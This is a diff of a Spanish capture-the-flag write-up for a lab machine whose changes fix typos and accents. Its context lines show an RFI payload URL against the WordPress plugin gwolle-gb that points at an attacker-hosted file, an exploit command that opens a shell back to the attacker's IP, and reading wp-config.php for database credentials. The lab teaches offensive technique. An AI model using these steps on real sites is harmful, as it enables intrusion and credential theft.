@@ -70,7 +70,7 @@ Solo tenemos 2 puertos abiertos:
 - 22 - Conexión mediante SSH
 - 80 - Protocolo HTTP para servicios web
 
-Vamos a ver que tenemos en la web de este laboratorio.
+Vamos a ver qué tenemos en la web de este laboratorio.
 
 Nos encontramos con la página por defecto de Apache, así que tendremos que realizar una enumeración de directorios a ver qué encontramos.
 
@@ -182,7 +182,7 @@ Vemos que hay un plugin vulnerable llamado **gwolle-gb** y el usuario **tiago**,
 
 Buscaremos información del plugin para ver si no es necesario iniciar sesión para explotar las vulnerabilidades.
 
-En la web de [Explot Database](https://www.exploit-db.com/exploits/38861) encontramos que este plugin es vulnerable a un Remote File Inclusión (RFI) y nos indica la forma de proceder.
+En la web de [Exploit Database](https://www.exploit-db.com/exploits/38861) encontramos que este plugin es vulnerable a un Remote File Inclusion (RFI) y nos indica la forma de proceder.
 
 ```txt
 http://[host]/wp-content/plugins/gwolle-gb/frontend/captcha/ajaxresponse.php?abspath=http://[hackers_website]
@@ -268,7 +268,7 @@ Primero tendremos que tener a la escucha nuestro equipo.
 ➤  🏠 Main Menu (m) 💀 Payloads (p) 🔄 Clear (Ctrl-L) 🚫 Quit (q/Ctrl-C)
 ```
 
-Una vez a la escucha ejecutamos el exploit para tener acceso a la maquina victima.
+Una vez a la escucha ejecutamos el exploit para tener acceso a la máquina víctima.
 
 ```bash
  python3 exploit.py http://remote.nyx/wordpress 10.0.11.11 443 8000
@@ -316,7 +316,7 @@ Estos ficheros no tienen un uso relevante para la escalada de privilegios, pero 
 
 El ataque de diccionario no ha tenido el efecto deseado y por consiguiente continuamos con otra tarea.
 
-Una de las tareas mas comunes es mirar el fichero *wp-config.php*  por si hay información relevante, solemos encontrar credenciales de bases de datos que nos pueden permitir intentar una reutilización de contraseñas.
+Una de las tareas más comunes es mirar el fichero *wp-config.php*  por si hay información relevante, solemos encontrar credenciales de bases de datos que nos pueden permitir intentar una reutilización de contraseñas.
 
 ```bash
 www-data@remote:/var/www/html/wordpress/wp-content/plugins/gwolle-gb/frontend/captcha$ cat /var/www/html/wordpress/wp-config.php
